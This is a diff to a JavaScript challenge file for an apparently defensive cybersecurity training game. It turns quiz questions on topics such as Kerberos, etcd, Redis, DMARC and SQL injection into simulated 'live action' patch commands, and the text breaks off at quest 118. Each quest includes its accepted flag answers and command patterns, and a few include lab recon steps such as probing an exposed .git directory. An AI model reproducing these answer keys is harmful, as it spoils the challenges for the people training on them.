+  makeQuest(89, 'elite', 'Windows & AD Forensics', 'EVTX Lateral Movement Logon Type 10 Hunt',
+    '[FORENSICS LAB] Search "/lab/evidence/evtx_security.log" ("grep 4624 evtx_security.log") to trace svc_backup RDP lateral movement and capture its FS{...} flag!',
+    ['fs{evtx_4624_rdp}'],
+    'Run: grep 4624 evtx_security.log', 'grep',
+    'Correlating Event 4624 Logon Types (3=Network, 10=RDP) exposes lateral movement timelines cleanly.',
+    { category: 'Forensics' }),
 
-  makeQuest(90, 'elite', 'Windows & AD', 'Golden Ticket Forgery Account',
-    'If an adversary compromises the password hash of which 6-letter built-in Active Directory account can they forge Kerberos TGT Golden Tickets for the entire domain?',
-    ['krbtgt'],
-    'Built-in Kerberos Ticket Granting Ticket account (6 letters).', 'status',
-    'Recovering from domain compromise requires resetting the krbtgt password TWICE (separated by ticket lifetime).'),
+  makeQuest(90, 'elite', 'Windows & AD Defense', 'Live KRBTGT Double-Reset Containment',
+    '[⚡ LIVE ACTION] Inspect "grep krbtgt evtx_security.log" — Golden Ticket forgery detected! Execute the mandatory double KRBTGT password rotation LIVE via "patch kerberos reset-krbtgt"!',
+    ['fs{krbtgt_twice_reset}', 'fs{patch_krbtgt}'],
+    'Step 1: grep krbtgt evtx_security.log  |  Step 2: patch kerberos reset-krbtgt', 'patch',
+    'Recovering from Golden Ticket compromise requires resetting krbtgt TWICE separated by ticket lifetime.',
+    { category: 'Forensics', missionType: 'live-action', actionPatterns: ['^patch\\s+kerberos\\s+reset-krbtgt$'], actionExample: 'patch kerberos reset-krbtgt' }),
 
-  makeQuest(91, 'elite', 'Network Forensics', 'Internet Route Hijack Defense',
-    'To prevent malicious ASN route leaks and BGP prefix hijacking at global internet exchanges, network operators sign ROAs using what 4-letter cryptographic framework?',
-    ['rpki', 'route origin validation', 'rov'],
-    'Resource Public Key Infrastructure (4 letters).', 'status',
-    'Deploying RPKI Route Origin Authorizations (ROAs) + ROV drops unauthorized BGP prefix announcements automatically.'),
+  makeQuest(91, 'elite', 'Network Hardening', 'Live BGP RPKI Route Origin Validation',
+    '[⚡ LIVE ACTION] Protect autonomous network prefixes against BGP route hijacks LIVE by signing ROAs and enabling ROV via "patch bgp rpki"!',
+    ['fs{patch_bgp_rpki}'],
+    'Execute live command: patch bgp rpki', 'patch',
+    'RPKI Route Origin Authorizations (ROAs) drop unauthorized BGP prefix announcements automatically.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+bgp\\s+rpki$'], actionExample: 'patch bgp rpki' }),
 
-  makeQuest(92, 'elite', 'AppSec & Containers', 'Software Bill of Materials Standard',
-    'After Log4Shell and XZ Utils supply-chain attacks, governments require a machine-readable inventory of every nested library inside a build. Name this 4-letter acronym.',
-    ['sbom', 'software bill of materials'],
-    'Short for Software Bill of Materials.', 'status',
-    'Generating CycloneDX or SPDX SBOMs in CI lets security teams locate vulnerable transitive dependencies in seconds.'),
+  makeQuest(92, 'elite', 'Supply Chain Defense', 'Live CycloneDX SBOM Generation',
+    '[⚡ LIVE ACTION] Generate a verifiable Software Bill of Materials across all build dependencies LIVE via "patch sbom generate"!',
+    ['fs{patch_sbom_gen}'],
+    'Execute live command: patch sbom generate', 'patch',
+    'Machine-readable CycloneDX/SPDX SBOMs locate vulnerable transitive libraries in seconds.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+sbom\\s+generate$'], actionExample: 'patch sbom generate' }),
 
-  makeQuest(93, 'elite', 'AppSec & Containers', 'Kubernetes Cluster Secret Store',
-    'Cloud Audit -> Misconfigured firewall exposed TCP/2379 on a Kubernetes control plane without mTLS, allowing unauthenticated reads of all cluster Secrets. Name this 4-letter datastore.',
-    ['etcd'],
-    'Distributed key-value store backing Kubernetes (4 letters).', 'status',
-    'Always bind etcd to private interfaces, require mutual TLS client certificates, and enable encryption at rest.'),
+  makeQuest(93, 'elite', 'Cloud & K8s Defense', 'Live Kubernetes etcd Mutual-TLS Lock',
+    '[⚡ LIVE ACTION] Seal exposed Kubernetes cluster secret store TCP/2379 with mutual TLS + encryption at rest LIVE via "patch etcd mtls"!',
+    ['fs{patch_etcd_mtls}'],
+    'Execute live command: patch etcd mtls', 'patch',
+    'Always bind etcd to private interfaces, require mTLS client certs, and encrypt Secrets at rest.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+etcd\\s+mtls$'], actionExample: 'patch etcd mtls' }),
 
-  makeQuest(94, 'elite', 'AppSec & Containers', 'Supply Chain Dependency Confusion',
-    'An attacker registers a public npm/PyPI package with the exact same name as a company\'s internal private package at version 99.0.0 so CI installs it. Name this 2-word attack: Dependency _____.',
-    ['dependency confusion', 'confusion', 'namespace confusion'],
-    'Dependency C________.', 'status',
-    'Use scoped registries (@org/pkg), lockfiles with SHA-512 integrity hashes, and private registry pinning.'),
+  makeQuest(94, 'elite', 'Supply Chain Defense', 'Live Dependency Confusion Lockfile Pinning',
+    '[⚡ LIVE ACTION] Inspect "/opt/app/package.json" ("cat /opt/app/package.json") — "internal-auth-helper": "^99.0.0" was hijacked from public npm! Fix it LIVE via "patch supply-chain pin-lockfile"!',
+    ['fs{dep_confusion_99}', 'fs{patch_lockfile_pin}'],
+    'Step 1: cat /opt/app/package.json  |  Step 2: patch supply-chain pin-lockfile', 'patch',
+    'Use scoped registries (@org/pkg), private registry pinning, and SHA-512 lockfile integrity hashes.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+supply-chain\\s+pin-lockfile$'], actionExample: 'patch supply-chain pin-lockfile' }),
 
-  makeQuest(95, 'elite', 'Malware & MITRE', 'Malware Pattern Matching Language',
-    'Threat researchers write portable binary and string signature rules ("rule Suspicious_ELF { strings: ... condition: ... }") using what 4-letter open-source engine?',
-    ['yara'],
-    'Created by VirusTotal — 4 letters starting with Y.', 'status',
-    'YARA lets blue teams scan disks, RAM dumps, and uploads deterministically for specific malware family artifacts.'),
+  makeQuest(95, 'elite', 'Malware Forensics', 'YARA Binary Signature Rule Verification',
+    '[FORENSICS LAB] Inspect "/lab/evidence/yara_sigma_soc.txt" via "grep YARA yara_sigma_soc.txt" and submit the exact FS{...} flag embedded in Rule #1!',
+    ['fs{yara_elf_rule}'],
+    'Run: grep YARA yara_sigma_soc.txt', 'grep',
+    'YARA enables deterministic binary and memory pattern hunting across endpoints and upload gateways.',
+    { category: 'Forensics' }),
 
-  makeQuest(96, 'elite', 'Malware & MITRE', 'Generic SIEM Detection Format',
-    'While YARA matches files and Snort/Suricata match packets, what 5-letter YAML open standard writes vendor-neutral SIEM log detection rules?',
-    ['sigma'],
-    'Greek letter (5 letters) — compiles to Splunk, Elastic, Sentinel, QRadar.', 'status',
-    'Sigma rules allow SOC analysts to share threat-hunting detections across completely different SIEM platforms.'),
+  makeQuest(96, 'elite', 'Malware Forensics', 'Sigma SIEM YAML Detection Verification',
+    '[FORENSICS LAB] Inspect "/lab/evidence/yara_sigma_soc.txt" via "grep SIGMA yara_sigma_soc.txt" and submit the exact FS{...} flag embedded in Rule #2!',
+    ['fs{sigma_siem_yaml}'],
+    'Run: grep SIGMA yara_sigma_soc.txt', 'grep',
+    'Sigma writes portable vendor-neutral SIEM detection rules compiling to Splunk, Elastic, and Wazuh.',
+    { category: 'Forensics' }),
 
-  makeQuest(97, 'elite', 'Linux & Kernel', 'In-Kernel Runtime Security Engine',
-    'Modern Linux EDR and cloud-native firewalls (Falco, Cilium, Tetragon) trace syscalls and drop malicious packets inside the kernel safely using what 4-letter technology?',
-    ['ebpf', 'bpf'],
-    'Extended Berkeley Packet Filter (4 letters).', 'status',
-    'eBPF provides near-zero-overhead syscall observability and runtime enforcement without risky kernel modules.'),
+  makeQuest(97, 'elite', 'Network Hardening', 'Live HTTP/2 CL.TE Request Smuggling Fix',
+    '[⚡ LIVE ACTION] Inspect "pcap http_smuggle.pcap" — catch the CL.TE desync smuggling GET /admin-flag! Eliminate HTTP/1.1 desync LIVE via "patch smuggle http2"!',
+    ['fs{clte_http2_fix}', 'fs{patch_smuggle_h2}'],
+    'Step 1: pcap http_smuggle.pcap  |  Step 2: patch smuggle http2', 'patch',
+    'Running binary-framed HTTP/2 end-to-end and rejecting ambiguous CL+TE headers eliminates smuggling.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+smuggle\\s+http2$'], actionExample: 'patch smuggle http2' }),
 
-  makeQuest(98, 'elite', 'Network Forensics', 'Mutual Certificate Authentication',
-    'Zero-Trust service meshes require BOTH the server AND the client to present signed X.509 certificates during the TLS handshake. Name this 4-letter protocol shorthand.',
-    ['mtls', 'mutual tls'],
-    'm + TLS.', 'status',
-    'mTLS prevents rogue machines on an internal network from even establishing a TCP application session with APIs.'),
+  makeQuest(98, 'elite', 'Cloud Hardening', 'Live Cloudflare Authenticated Origin Pulls (mTLS)',
+    '[⚡ LIVE ACTION] Stop origin-IP WAF bypass attacks by enforcing Cloudflare mTLS client certificates on origin TCP/443 LIVE via "patch cloudflare aop"!',
+    ['fs{patch_cf_aop}'],
+    'Execute live command: patch cloudflare aop', 'patch',
+    'Authenticated Origin Pulls + firewalling TCP/443 strictly to proxy IP ranges defeat origin bypass.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+cloudflare\\s+aop$'], actionExample: 'patch cloudflare aop' }),
 
-  makeQuest(99, 'elite', 'Network Forensics', 'CIDR /27 Incident Containment',
-    'Critical Containment -> Ransomware beacon originated at 10.99.240.142/27. Use "cidr 10.99.240.142/27" and submit the exact LAST usable host IP in that subnet.',
+  makeQuest(99, 'elite', 'Network Forensics', 'CIDR /27 Last Usable Host Containment',
+    '[NETWORK LAB] Ransomware beacon originated at 10.99.240.142/27. Run "cidr 10.99.240.142/27" and submit the exact LAST usable host IP (broadcast - 1)!',
     ['10.99.240.158'],
-    'Run: cidr 10.99.240.142/27 — read "Usable Range" end IP!', 'cidr',
-    'Fast, exact subnet isolation stops lateral spread during live ransomware response without taking down adjacent systems.'),
+    'Run: cidr 10.99.240.142/27 — subtract 1 from the Broadcast IP (10.99.240.159 -> 10.99.240.158)!', 'cidr',
+    'Exact subnet containment halts lateral ransomware spread without knocking adjacent segments offline.',
+    { category: 'Misc' }),
 
-  makeQuest(100, 'elite', 'SOC & Crypto', 'Grandmaster Final — Multi-Stage Boss',
-    `FINAL BOSS (CTF-100) -> Combine 4 tools on this live artifact! JWT: "${b64url({ alg: 'EdDSA', tier: 'ELITE' })}.${b64url({ op: 'CTF-100', payload: xorHex(rev(b64('GRANDMASTER_WHITEHAT')), 0x2F) })}.verified". Decode JWT -> xor 0x2F <payload> -> rev -> b64dec!`,
-    ['grandmaster_whitehat', 'fs{grandmaster_whitehat}'],
+  makeQuest(100, 'elite', 'SOC & Crypto', 'Quad-Stage Elite Boss (JWT -> XOR -> Rev -> B64)',
+    `[CRYPTO BOSS] Combine 4 offline tools on this live artifact! JWT: "${b64url({ alg: 'EdDSA', tier: 'ELITE' })}.${b64url({ op: 'CTF-100', payload: xorHex(rev(b64('FS{GRANDMASTER_100_BOSS}')), 0x2F) })}.verified". Chain: jwtdec -> xor 0x2F <payload> -> rev -> b64dec!`,
+    ['fs{grandmaster_100_boss}'],
     'Chain: jwtdec <tok> -> xor 0x2F <payload> -> rev <out> -> b64dec <out>', 'jwtdec',
-    'Multi-stage cryptographic recovery proves disciplined end-to-end blue-team analytical skill!'),
+    'Multi-stage cryptographic recovery proves disciplined end-to-end blue-team analytical skill!',
+    { category: 'Crypto' }),
 
-  /* ==================== +20 DEFENSIVE STRATEGY CHALLENGES (101 - 120) ==================== */
-  makeQuest(101, 'easy', 'Account Defense', 'Phishing-Resistant Hardware MFA',
-    'Scammers use AiTM phishing proxies to steal 6-digit SMS and app OTP codes. Which 5-character open authentication standard (used by YubiKey & Passkeys) binds login cryptographically to the real domain?',
-    ['fido2', 'webauthn', 'passkey', 'u2f'],
-    'Starts with FIDO... (or WebAuthn).', 'status',
-    'FIDO2 / WebAuthn passkeys verify the exact TLS origin domain in hardware, neutralizing phishing proxies completely.'),
+  /* ==================== +20 LIVE DEFENSIVE OPERATIONS (101 - 120) ==================== */
+  makeQuest(101, 'easy', 'Account Defense', 'Live Phishing-Resistant FIDO2 MFA Upgrade',
+    '[⚡ LIVE ACTION] AiTM phishing proxies intercept SMS & TOTP codes. Upgrade operator authentication to hardware-bound FIDO2/WebAuthn passkeys LIVE via "patch mfa fido2"!',
+    ['fs{patch_mfa_fido2}'],
+    'Execute live command: patch mfa fido2', 'patch',
+    'FIDO2/WebAuthn cryptographically binds login to the real TLS domain, defeating phishing proxies completely.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+mfa\\s+fido2$'], actionExample: 'patch mfa fido2' }),
 
-  makeQuest(102, 'easy', 'Database Defense', 'Loopback-Only Database Binding',
-    'You deploy PostgreSQL or Redis for a local web server and must prevent external internet scanners from reaching the DB port. Which exact IPv4 loopback address should you bind it to?',
-    ['127.0.0.1', 'localhost'],
-    'Standard IPv4 loopback address starting with 127.', 'status',
-    'Binding databases strictly to 127.0.0.1 or a private WireGuard interface eliminates direct internet DB attacks.'),
+  makeQuest(102, 'easy', 'Database Defense', 'Live PostgreSQL Loopback Binding Hardening',
+    '[⚡ LIVE ACTION] Run "ss -tulnp" — PostgreSQL is exposed publicly on 0.0.0.0:5432! Bind it strictly to 127.0.0.1 LIVE via "patch postgres bind=127.0.0.1"!',
+    ['fs{patch_pg_bind}'],
+    'Step 1: ss -tulnp  |  Step 2: patch postgres bind=127.0.0.1', 'patch',
+    'Binding databases strictly to 127.0.0.1 or a private WireGuard interface eliminates direct internet DB attacks.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+postgres\\s+bind=127\\.0\\.0\\.1$'], actionExample: 'patch postgres bind=127.0.0.1' }),
 
-  makeQuest(103, 'easy', 'Webserver Defense', 'Disable Nginx Directory Listing',
-    'Misconfigured webservers expose raw directory listings of /backups/ or /uploads/. Which 9-letter Nginx directive must be set to "off" to stop directory browsing?',
-    ['autoindex', 'autoindex off'],
-    'Single word combining auto + index.', 'status',
-    'Setting "autoindex off;" and "server_tokens off;" hides file listings and exact version banners from scanners.'),
+  makeQuest(103, 'easy', 'Webserver Defense', 'Live Exposed .git Directory Block',
+    '[⚡ LIVE ACTION] Probe "curl http://10.10.50.90/.git/HEAD" — private repo metadata is publicly readable! Seal dot-directories LIVE via "patch nginx deny-git"!',
+    ['fs{git_head_exposed_90}', 'fs{patch_nginx_denygit}'],
+    'Step 1: curl http://10.10.50.90/.git/HEAD  |  Step 2: patch nginx deny-git', 'patch',
+    'Always deny public HTTP access to hidden dotfiles (/.git) and never deploy .git folders to webroot.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+nginx\\s+deny-git$'], actionExample: 'patch nginx deny-git' }),
 
-  makeQuest(104, 'easy', 'Account Defense', 'SIM-Swap Account Hijack Defense',
-    'Fraudsters bribe or trick mobile carriers into transferring a victim\'s phone number to a rogue SIM card to intercept text-message login codes. Name this 2-word attack (___ Swap).',
-    ['sim swap', 'sim-swap', 'sim swapping', 'sim jacking'],
-    'Two words: SIM ____.', 'status',
-    'Never use SMS as your primary 2FA on email, banking, or social media — switch to TOTP authenticator apps or FIDO2 hardware keys.'),
+  makeQuest(104, 'easy', 'Account Defense', 'Live SIM-Swap SMS 2FA Elimination',
+    '[⚡ LIVE ACTION] Eliminate carrier SIM-swap account hijacking by replacing SMS 2FA with TOTP/FIDO2 LIVE via "patch sim-swap totp-fido2"!',
+    ['fs{patch_simswap}'],
+    'Execute live command: patch sim-swap totp-fido2', 'patch',
+    'Never rely on SMS as primary 2FA for banking, email, or developer accounts — use hardware FIDO2 or TOTP.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+sim-swap\\s+totp-fido2$'], actionExample: 'patch sim-swap totp-fido2' }),
 
-  makeQuest(105, 'easy', 'Backup Defense', 'Ransomware-Proof 3-2-1 Backup Rule',
-    'In the classic 3-2-1 backup strategy (3 copies, 2 media types, 1 offsite), what crucial 4th property ensures even a compromised admin account cannot delete or encrypt your offsite backup?',
-    ['immutable', 'air-gapped', 'offline', 'immutability', 'worm'],
-    'Read-only / unchangeable backups (starts with immut... or offline).', 'status',
-    'Immutable object-lock or offline air-gapped backups guarantee clean recovery from ransomware without ever paying extortion.'),
+  makeQuest(105, 'easy', 'Backup Defense', 'Live Ransomware-Proof Immutable 3-2-1 Lock',
+    '[⚡ LIVE ACTION] Lock offsite 3-2-1 backups into append-only WORM immutable storage so ransomware cannot wipe snapshots LIVE via "patch backup immutable"!',
+    ['fs{patch_backup_worm}'],
+    'Execute live command: patch backup immutable', 'patch',
+    'Immutable/air-gapped 3-2-1 backups guarantee clean recovery from ransomware without ever paying extortion.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+backup\\s+immutable$'], actionExample: 'patch backup immutable' }),
 
-  makeQuest(106, 'normal', 'Database Defense', 'PostgreSQL Modern Password Hash',
-    'In PostgreSQL pg_hba.conf, legacy "md5" password auth is deprecated. Which modern salted challenge-response method (scram-___-___) should defenders enforce?',
-    ['scram-sha-256', 'scram-sha256', 'scram'],
-    'SCRAM paired with SHA-256 (hyphenated).', 'status',
-    'Enforcing scram-sha-256 plus hostssl in pg_hba.conf protects database credentials in transit and at rest.'),
+  makeQuest(106, 'normal', 'Database Defense', 'Live PostgreSQL SCRAM-SHA-256 Upgrade',
+    '[⚡ LIVE ACTION] Inspect "/etc/postgresql/pg_hba.conf" ("cat /etc/postgresql/pg_hba.conf") — legacy md5 auth is active! Upgrade LIVE via "patch postgres scram-sha-256"!',
+    ['fs{pg_scram_256}', 'fs{patch_pg_scram}'],
+    'Step 1: cat /etc/postgresql/pg_hba.conf  |  Step 2: patch postgres scram-sha-256', 'patch',
+    'Enforcing scram-sha-256 plus hostssl in pg_hba.conf protects database credentials cleanly.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+postgres\\s+scram-sha-256$'], actionExample: 'patch postgres scram-sha-256' }),
 
-  makeQuest(107, 'normal', 'Webserver Defense', 'Nginx Request Rate-Limiting Directive',
-    'To stop brute-force login floods and Layer-7 scraper abuse at the webserver edge, which Nginx http-block directive defines a shared per-IP rate zone (limit_req_____)?',
-    ['limit_req_zone', 'limit_req'],
-    'limit_req_ + 4-letter word for area.', 'status',
-    'Pairing limit_req_zone with burst/nodelay stops automated credential stuffing before requests ever hit your app or database.'),
+  makeQuest(107, 'normal', 'Webserver Defense', 'Live Nginx Edge Rate-Limiting Deployment',
+    '[⚡ LIVE ACTION] Inspect "/etc/nginx/nginx.conf" — limit_req_zone is missing! Deploy per-IP edge rate limiting LIVE via "patch nginx rate-limit"!',
+    ['fs{patch_nginx_ratelimit}'],
+    'Execute live command: patch nginx rate-limit', 'patch',
+    'Pairing limit_req_zone with burst/nodelay stops brute-force floods before requests ever reach your database.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+nginx\\s+rate-limit$'], actionExample: 'patch nginx rate-limit' }),
 
-  makeQuest(108, 'normal', 'Account Defense', 'Rogue Third-Party Social App Cleanup',
-    'Attackers trick creators into approving malicious "Analytics Booster" social media integrations that keep access even after a password change. Which 5-letter authorization protocol tokens must you revoke in Connected Apps?',
-    ['oauth', 'oauth2', 'oauth 2.0'],
-    'Open Authorization standard (5 letters).', 'status',
-    'After any suspected account compromise, change passwords, log out all sessions, AND revoke every suspicious OAuth connected app!'),
+  makeQuest(108, 'normal', 'Account Defense', 'Live Rogue OAuth Connected Apps Revocation',
+    '[⚡ LIVE ACTION] A trojanized third-party analytics app retained OAuth refresh tokens after a password reset! Revoke rogue OAuth tokens LIVE via "patch oauth revoke-apps"!',
+    ['fs{patch_oauth_revoke}'],
+    'Execute live command: patch oauth revoke-apps', 'patch',
+    'After any account compromise, rotate passwords, log out all sessions, AND revoke every untrusted OAuth app!',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+oauth\\s+revoke-apps$'], actionExample: 'patch oauth revoke-apps' }),
 
-  makeQuest(109, 'normal', 'Anti-Scam Defense', 'Business Email Compromise Acronym',
-    'Scammers spoof a CEO or vendor email requesting an urgent bank wire change. Name this 3-letter financial cybercrime category (mitigated via out-of-band phone callback verification).',
-    ['bec', 'business email compromise'],
-    '3-letter acronym: Business Email Compromise.', 'status',
-    'Never authorize wire transfers or gift-card purchases from email alone — always verify on a previously known phone number.'),
+  makeQuest(109, 'normal', 'Anti-Scam Defense', 'Live DMARC Reject Email Spoofing Lock',
+    '[⚡ LIVE ACTION] Enforce strict DMARC p=reject + SPF/DKIM alignment to block CEO/vendor BEC spoofing LIVE via "patch email dmarc=reject"!',
+    ['fs{patch_email_dmarc}'],
+    'Execute live command: patch email dmarc=reject', 'patch',
+    'Always verify urgent payment changes via out-of-band phone callback AND enforce DMARC p=reject.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+email\\s+dmarc=reject$'], actionExample: 'patch email dmarc=reject' }),
 
-  makeQuest(110, 'normal', 'Blue Team Tools', 'Open-Source Linux Security Auditor',
-    'Which popular 5-letter open-source Linux auditing CLI tool ("sudo <tool> audit system") scans Debian/Ubuntu servers for weak SSH configs, missing firewalls, kernel settings, and gives a hardening score?',
-    ['lynis'],
-    '5-letter security auditing tool by CISOfy starting with Ly...', 'status',
-    'Running "sudo lynis audit system" quarterly gives solo defenders and blue teams an instant prioritized hardening checklist.'),
+  makeQuest(110, 'normal', 'Database Defense', 'Live Redis Loopback Bind Lock',
+    '[⚡ LIVE ACTION] Inspect "/etc/redis/redis.conf" ("cat /etc/redis/redis.conf") — Redis is bound to 0.0.0.0:6379! Bind it strictly to loopback LIVE via "patch redis bind=127.0.0.1"!',
+    ['fs{redis_bind_loopback}', 'fs{patch_redis_bind}'],
+    'Step 1: cat /etc/redis/redis.conf  |  Step 2: patch redis bind=127.0.0.1', 'patch',
+    'Unauthenticated Redis on 0.0.0.0:6379 is hijacked within minutes — always bind to 127.0.0.1.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+redis\\s+bind=127\\.0\\.0\\.1$'], actionExample: 'patch redis bind=127.0.0.1' }),
 
-  makeQuest(111, 'hard', 'Webserver Defense', 'Stop Webshell Execution in Uploads',
-    'A classic website compromise lets an attacker upload evil.php into /var/www/uploads/ and visit it to gain RCE. Besides validating magic bytes, what must your webserver block inside /uploads/? (Two words: script _____ or PHP execution).',
-    ['script execution', 'php execution', 'code execution', 'execution'],
-    'Never allow the webserver to execute uploaded files (______ execution).', 'status',
-    'Store user uploads outside webroot or serve /uploads/ strictly as static downloads with execution disabled and random filenames.'),
+  makeQuest(111, 'hard', 'Webserver Defense', 'Live Uploads PHP Execution Block',
+    '[⚡ LIVE ACTION] Inspect "/etc/nginx/nginx.conf" — /uploads/ forwards files to PHP FastCGI (webshell RCE risk!). Disable script execution in /uploads/ LIVE via "patch nginx no-exec-uploads"!',
+    ['fs{patch_nginx_noexec}'],
+    'Step 1: cat /etc/nginx/nginx.conf  |  Step 2: patch nginx no-exec-uploads', 'patch',
+    'Serve user uploads strictly as static files outside webroot with script execution completely disabled.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+nginx\\s+no-exec-uploads$'], actionExample: 'patch nginx no-exec-uploads' }),
 
-  makeQuest(112, 'hard', 'Database Defense', 'Redis Authentication Directive',
-    'Unauthenticated Redis instances exposed on TCP/6379 are hijacked within minutes by cryptominers and SSH-key writers. Which 11-letter redis.conf directive enforces password authentication (and pairs with ACLs)?',
-    ['requirepass', 'acl'],
-    'Combines require + pass.', 'status',
-    'Always bind Redis to 127.0.0.1, enable ACL/requirepass, and rename or disable dangerous commands like FLUSHALL and CONFIG.'),
+  makeQuest(112, 'hard', 'Database Defense', 'Live Redis ACL & requirepass Lock',
+    '[⚡ LIVE ACTION] In "/etc/redis/redis.conf", requirepass is commented out! Enforce strong Redis ACL authentication LIVE via "patch redis requirepass=on"!',
+    ['fs{patch_redis_pass}'],
+    'Execute live command: patch redis requirepass=on', 'patch',
+    'Enable Redis requirepass/ACLs and disable dangerous commands like FLUSHALL and CONFIG.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+redis\\s+requirepass(=on)?$'], actionExample: 'patch redis requirepass=on' }),
 
-  makeQuest(113, 'hard', 'Account Defense', 'Infostealer Session Hijack Response',
-    'A creator ran a trojanized "sponsor PDF/EXE" that stole browser cookies, bypassing 2FA on YouTube/X/Facebook. Changing the password alone sometimes fails — what active browser artifacts must be revoked immediately?',
-    ['sessions', 'session cookies', 'cookies', 'tokens', 'active sessions'],
-    'Sign out all active ________ / revoke stolen ________.', 'status',
-    'Infostealers hijack live session cookies; immediately clean/reinstall the infected OS, then use "Sign out of all devices" + rotate passwords from a clean device!'),
+  makeQuest(113, 'hard', 'Account Defense', 'Live Infostealer Session Cookie Revocation',
+    '[⚡ LIVE ACTION] An infostealer hijacked active browser session cookies! Invalidate all active session tokens globally LIVE via "patch session revoke-all"!',
+    ['fs{patch_session_revoke}'],
+    'Execute live command: patch session revoke-all', 'patch',
+    'Reinstalling clean OS + signing out ALL active sessions + rotating credentials defeats cookie infostealers.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+session\\s+revoke-all$'], actionExample: 'patch session revoke-all' }),
 
-  makeQuest(114, 'hard', 'Blue Team Tools', 'Open-Source SIEM & Host EDR Platform',
-    'Which 5-letter open-source XDR/SIEM platform (agent + manager + dashboard) provides free real-time File Integrity Monitoring (FIM), vulnerability detection, and log alerting for blue teams?',
-    ['wazuh'],
-    '5-letter open-source SIEM/FIM tool starting with W.', 'status',
-    'Wazuh deploys lightweight agents across Linux and Windows hosts so even small companies get enterprise-grade FIM and intrusion alerting for free.'),
+  makeQuest(114, 'hard', 'Web Hardening', 'Live XML Parser DTD Disabling',
+    '[⚡ LIVE ACTION] Earlier "grep ENTITY /var/log/waf.log" caught an XXE attack! Disable external DTD resolution in the XML parser LIVE via "patch xml disable-dtd"!',
+    ['fs{patch_xml_nodtd}'],
+    'Execute live command: patch xml disable-dtd', 'patch',
+    'Disabling DTD/DOCTYPE declarations in XML parsers eliminates XXE file-disclosure bugs completely.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+xml\\s+disable-dtd$'], actionExample: 'patch xml disable-dtd' }),
 
-  makeQuest(115, 'hard', 'Blue Team Tools', 'High-Speed Network IDS/IPS Engine',
-    'Which 8-letter multi-threaded open-source Network IDS/IPS engine inspects live PCAP/interface traffic against Emerging Threats rules to alert or drop malicious payloads in real time?',
-    ['suricata', 'snort'],
-    '8-letter IDS named after the meerkat species.', 'status',
-    'Pairing Suricata network inspection with host-level auditd/Wazuh gives defenders full visibility from wire to syscall.'),
+  makeQuest(115, 'hard', 'AppSec Defense', 'Live Second-Order SQLi Parameterization',
+    '[⚡ LIVE ACTION] Inspect "/opt/app/sql_report.py" ("cat /opt/app/sql_report.py") — nightly_report() concatenates DB values into raw SQL! Convert it to parameterized queries LIVE via "patch sql parameterized"!',
+    ['fs{sql_param_safe}', 'fs{patch_sql_param}'],
+    'Step 1: cat /opt/app/sql_report.py  |  Step 2: patch sql parameterized', 'patch',
+    'Treat data read back from your own database as untrusted and parameterize every SQL statement.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+sql\\s+parameterized$'], actionExample: 'patch sql parameterized' }),
 
-  makeQuest(116, 'elite', 'Database Defense', 'Defense-in-Depth Data-at-Rest Protection',
-    'If an attacker steals a raw cloud volume snapshot or physical backup drive, what 3-letter database/storage encryption capability (Transparent Data Encryption) keeps raw disk pages unreadable without the separate KMS key?',
-    ['tde', 'kms', 'transparent data encryption', 'luks'],
-    '3-letter acronym: Transparent Data Encryption (or LUKS/KMS).', 'status',
-    'Always separate encryption keys (managed via KMS/HSM) from encrypted database backups so stolen storage files remain mathematically useless.'),
+  makeQuest(116, 'elite', 'Database Defense', 'Live Database TDE + KMS Key Separation',
+    '[⚡ LIVE ACTION] Protect raw volume snapshots and physical backups with Transparent Data Encryption backed by a separate KMS/HSM LIVE via "patch db tde-kms"!',
+    ['fs{patch_db_tdekms}'],
+    'Execute live command: patch db tde-kms', 'patch',
+    'Separating KMS encryption keys from encrypted database backups renders stolen disk snapshots unreadable.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+db\\s+tde-kms$'], actionExample: 'patch db tde-kms' }),
 
-  makeQuest(117, 'elite', 'Webserver Defense', 'Authenticated Origin Pulls Defense',
-    'Attackers discover your real origin server IP via historical DNS records and send DDoS/WAF-bypass traffic directly to your VPS, skipping Cloudflare. Which Cloudflare TLS feature makes your origin reject any request not signed by Cloudflare\'s client certificate?',
-    ['authenticated origin pulls', 'origin pulls', 'mtls', 'aop'],
-    'Authenticated ______ Pulls (or mTLS).', 'status',
-    'Combine Authenticated Origin Pulls + firewalling TCP/443 strictly to Cloudflare IP ranges so origin-bypass attacks hit a brick wall.'),
+  makeQuest(117, 'elite', 'Cloud & IAM', 'Live Just-In-Time (JIT) Admin Elevation',
+    '[⚡ LIVE ACTION] Eliminate 24/7 standing Administrator roles by enforcing time-bound Just-In-Time elevation LIVE via "patch iam jit"!',
+    ['fs{patch_iam_jit}'],
+    'Execute live command: patch iam jit', 'patch',
+    'JIT elevation shrinks standing privilege exposure from 365 days/year down to minutes.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+iam\\s+jit$'], actionExample: 'patch iam jit' }),
 
-  makeQuest(118, 'elite', 'Architecture Defense', 'Eliminating Standing Admin Privileges',
